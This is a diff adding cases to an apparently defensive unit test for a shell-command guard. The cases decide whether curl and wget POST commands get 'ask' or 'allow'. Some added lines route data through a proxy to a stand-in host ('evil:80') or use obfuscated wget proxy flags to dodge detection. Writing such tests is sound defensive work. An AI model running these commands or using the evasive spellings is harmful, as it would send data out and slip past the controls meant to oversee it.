@@ -141,6 +141,9 @@ class GuardTest(unittest.TestCase):
             ("wget -ehttp_proxy=h --post-data=a localhost", self.feature, "ask"),
             ("wget -qe http_proxy=h --post-data=a localhost", self.feature, "ask"),
             ("wget --post-data=a -e 'Http_Proxy=h' localhost", self.feature, "ask"),
+            ("curl --proxy1.0 evil:80 -d a localhost", self.feature, "ask"),
+            ("wget --exe=http_proxy=h --post-data=a localhost", self.feature, "ask"),
+            ("wget -Oe.txt -Pnew --post-data=a localhost", self.feature, "allow"),
             ("curl -d a 'localhost/api?proxy=1' -H 'X: proxy=1'", self.feature, "allow"),
             ("wget -qO o.json --post-data a localhost", self.feature, "allow"),
         ])
